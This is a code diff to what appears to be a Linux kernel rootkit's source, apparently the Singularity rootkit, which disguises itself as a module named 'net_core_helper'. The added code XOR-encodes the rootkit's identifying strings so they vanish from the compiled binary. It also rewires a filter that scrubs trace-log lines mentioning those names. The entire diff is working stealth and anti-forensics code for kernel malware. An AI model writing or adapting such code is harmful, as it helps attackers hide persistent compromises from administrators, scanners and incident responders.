@@ -1171,6 +1171,50 @@ static notrace bool line_has_our_trampoline(const char *line)
     return addr && nch_self(addr);
 }
 
+/* F2: XOR-decoded identity strings (key=0x5A); decoded once on first use */
+static notrace const char *nch_str_singularity(void)
+{
+    static unsigned char buf[] = { 0x29,0x33,0x34,0x3d,0x2f,0x36,0x3b,0x28,0x33,0x2e,0x23,0x00 };
+    static bool decoded;
+    if (!decoded) { unsigned char *p = buf; while(*p) *p++ ^= 0x5A; decoded = true; }
+    return (const char *)buf;
+}
+static notrace const char *nch_str_Singularity(void)
+{
+    static unsigned char buf[] = { 0x09,0x33,0x34,0x3d,0x2f,0x36,0x3b,0x28,0x33,0x2e,0x23,0x00 };
+    static bool decoded;
+    if (!decoded) { unsigned char *p = buf; while(*p) *p++ ^= 0x5A; decoded = true; }
+    return (const char *)buf;
+}
+static notrace const char *nch_str_net_core_helper(void)
+{
+    static unsigned char buf[] = { 0x34,0x3f,0x2e,0x05,0x39,0x35,0x28,0x3f,0x05,0x32,0x3f,0x36,0x2a,0x3f,0x28,0x00 };
+    static bool decoded;
+    if (!decoded) { unsigned char *p = buf; while(*p) *p++ ^= 0x5A; decoded = true; }
+    return (const char *)buf;
+}
+static notrace const char *nch_str_nch_prefix(void)
+{
+    static unsigned char buf[] = { 0x34,0x39,0x32,0x05,0x00 };
+    static bool decoded;
+    if (!decoded) { unsigned char *p = buf; while(*p) *p++ ^= 0x5A; decoded = true; }
+    return (const char *)buf;
+}
+static notrace const char *nch_str_matheuz(void)
+{
+    static unsigned char buf[] = { 0x37,0x3b,0x2e,0x32,0x3f,0x2f,0x20,0x00 };
+    static bool decoded;
+    if (!decoded) { unsigned char *p = buf; while(*p) *p++ ^= 0x5A; decoded = true; }
+    return (const char *)buf;
+}
+static notrace const char *nch_str_obliviate(void)
+{
+    static unsigned char buf[] = { 0x35,0x38,0x36,0x33,0x2c,0x33,0x3b,0x2e,0x3f,0x00 };
+    static bool decoded;
+    if (!decoded) { unsigned char *p = buf; while(*p) *p++ ^= 0x5A; decoded = true; }
+    return (const char *)buf;
+}
+
 notrace static bool line_contains_sensitive_info(const char *line)
 {
     const char *p;
@@ -1294,14 +1338,14 @@ notrace static bool line_contains_sensitive_info(const char *line)
             break;
 
         case 's':
-            if (strncmp(p, "singularity", 11) == 0) return true;
+            if (strncmp(p, nch_str_singularity(), 11) == 0) return true;
 
             if (strncmp(p, "security_sid_to_context_core", 28) == 0)
                 return true;
             break;
 
         case 'S':
-            if (strncmp(p, "Singularity", 11) == 0) return true;
+            if (strncmp(p, nch_str_Singularity(), 11) == 0) return true;
             break;
 
         case 'u':
@@ -1312,17 +1356,17 @@ notrace static bool line_contains_sensitive_info(const char *line)
             break;
 
         case 'm':
-            if (strncmp(p, "matheuz", 7) == 0) return true;
+            if (strncmp(p, nch_str_matheuz(), 7) == 0) return true;
             break;
 
         case 'n':
             /* v6.4x: trace-format module events print the bare module name
              * ("<...> module_load: net_core_helper"), so match it here
              * instead of adding a hot-path print_trace_line hook. */
-            if (strncmp(p, "net_core_helper", 15) == 0) return true;
+            if (strncmp(p, nch_str_net_core_helper(), 15) == 0) return true;
             /* v8.3+: internal symbols (nch_init/nch_exit/nch_patterns/
-             * nch_decode_patterns/...) — filter any "nch_" prefix. */
-            if (strncmp(p, "nch_", 4) == 0) return true;
+             * nch_decode_patterns/...) — filter any nch_ prefix. */
+            if (strncmp(p, nch_str_nch_prefix(), 4) == 0) return true;
             break;
 
         case 'k':
@@ -1331,7 +1375,7 @@ notrace static bool line_contains_sensitive_info(const char *line)
             break;
 
         case 'o':
-            if (strncmp(p, "obliviate", 9) == 0) return true;
+            if (strncmp(p, nch_str_obliviate(), 9) == 0) return true;
             break;
 
         case 'f':
